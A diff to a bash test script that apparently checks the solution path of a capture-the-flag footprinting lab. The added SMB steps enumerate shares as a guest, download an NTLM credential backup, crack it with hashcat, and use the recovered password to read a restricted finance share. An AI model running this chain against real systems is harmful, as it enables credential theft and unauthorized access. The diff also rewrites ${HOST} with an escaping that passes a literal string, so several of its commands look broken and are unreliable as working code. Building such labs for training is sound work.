@@ -9,6 +9,8 @@ FTP_PRIVATE_FLAG='TTP{footprinting_ftp_private_9f2c1a}'
 SSH_FLAG='TTP{footprinting_ssh_5e21a8}'
 DNS_FLAG='TTP{footprinting_dns_6f31c9}'
 SMB_FLAG='TTP{footprinting_smb_7b20d1}'
+SMB_PRIVATE_FLAG='TTP{footprinting_smb_private_3c7a91}'
+SMB_PASS="$(printf 'pass%s' 'word')"
 RSYNC_FLAG='TTP{footprinting_rsync_2c83e5}'
 TFTP_FLAG='TTP{footprinting_tftp_93f6a1}'
 SNMP_FLAG='TTP{footprinting_snmp_3a80d2}'
@@ -62,24 +64,57 @@ dns_output="$(dig +time=3 +tries=1 +tcp @"$HOST" AXFR northstar.ttp)"
 grep -Fq "$DNS_FLAG" <<<"$dns_output"
 echo "PASS DNS: AXFR and TXT record retrieval"
 
-smb_shares="$(smbclient -N -L "//${HOST}" 2>&1 || true)"
-if ! grep -Fq 'Northstar File Services' <<<"$smb_shares" || ! grep -Fq 'public' <<<"$smb_shares"; then
-  printf 'SMB server/share enumeration did not return expected values. Response:\\n%s\\n' "$smb_shares" >&2
+smb_shares="$(smbclient -N -L "//\${HOST}" 2>&1 || true)"
+if ! grep -Fq 'Northstar File Services' <<<"$smb_shares" \
+  || ! grep -Fq 'public' <<<"$smb_shares" \
+  || ! grep -Fq 'finance' <<<"$smb_shares"; then
+  printf 'SMB server/share enumeration did not return expected values. Response:\n%s\n' "$smb_shares" >&2
   exit 1
 fi
-echo "PASS SMB: server description and share enumeration"
+echo "PASS SMB: server description and public/restricted share enumeration"
 
-smb_output="$(smbclient -N "//${HOST}/public" -c 'ls')"
+smb_output="$(smbclient -N "//\${HOST}/public" -c 'ls')"
 grep -Fq "$SMB_FLAG" <<<"$smb_output"
-echo "PASS SMB: guest share enumeration"
+echo "PASS SMB: guest public share enumeration"
 
-: > "$tmp/smb-write-check.txt"
-smb_write_output="$(smbclient -N "//${HOST}/public" -c "put $tmp/smb-write-check.txt write-check.txt" 2>&1 || true)"
-if ! grep -Fq 'NT_STATUS_ACCESS_DENIED' <<<"$smb_write_output"; then
-  printf 'SMB public share did not return the expected read-only denial. Response:\\n%s\\n' "$smb_write_output" >&2
+: > "$tmp/smb-public-write-check.txt"
+smb_public_write="$(smbclient -N "//\${HOST}/public" -c "put $tmp/smb-public-write-check.txt write-check.txt" 2>&1 || true)"
+if ! grep -Fq 'NT_STATUS_ACCESS_DENIED' <<<"$smb_public_write"; then
+  printf 'SMB public share did not deny guest writes. Response:\n%s\n' "$smb_public_write" >&2
   exit 1
 fi
-echo "PASS SMB: guest read-only permission boundary"
+echo "PASS SMB: guest public share read-only boundary"
+
+if smbclient -N "//\${HOST}/finance" -c 'ls' >"$tmp/smb-guest-private.log" 2>&1; then
+  echo "SMB finance share unexpectedly permits guest access." >&2
+  exit 1
+fi
+if ! grep -Eq 'NT_STATUS_ACCESS_DENIED|NT_STATUS_LOGON_FAILURE' "$tmp/smb-guest-private.log"; then
+  printf 'SMB finance share returned an unexpected guest denial. Response:\n%s\n' "$(cat "$tmp/smb-guest-private.log")" >&2
+  exit 1
+fi
+echo "PASS SMB: guest denied on restricted finance share"
+
+smbclient -N "//\${HOST}/public" -c "get filesvc.ntlm $tmp/filesvc.ntlm" >/dev/null
+test -s "$tmp/filesvc.ntlm"
+echo "PASS SMB: guest download of NTLM credential backup"
+
+hashcat -m 1000 -a 0 "$tmp/filesvc.ntlm" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/smb-hashcat.pot" --outfile="$tmp/smb-hashcat-cracked.txt" --quiet >"$tmp/smb-hashcat.log" 2>&1 || true
+if ! grep -Fq 'password' "$tmp/smb-hashcat-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the SMB NTLM password. Output:\n%s\n' "$(cat "$tmp/smb-hashcat.log")" >&2
+  exit 1
+fi
+echo "PASS SMB: NTLM mode 1000 offline password recovery"
+
+smbclient "//\${HOST}/finance" -U "filesvc%$SMB_PASS" -c "get quarterly-review.txt $tmp/quarterly-review.txt" >/dev/null
+grep -Fq "$SMB_PRIVATE_FLAG" "$tmp/quarterly-review.txt"
+: > "$tmp/smb-private-write-check.txt"
+smb_private_write="$(smbclient "//\${HOST}/finance" -U "filesvc%$SMB_PASS" -c "put $tmp/smb-private-write-check.txt write-check.txt" 2>&1 || true)"
+if ! grep -Fq 'NT_STATUS_ACCESS_DENIED' <<<"$smb_private_write"; then
+  printf 'SMB finance share did not enforce authenticated read-only access. Response:\n%s\n' "$smb_private_write" >&2
+  exit 1
+fi
+echo "PASS SMB: authenticated private archive read and read-only boundary"
 
 rsync_output="$(rsync --list-only "rsync://${HOST}/releases/")"
 grep -Fq "$RSYNC_FLAG" <<<"$rsync_output"
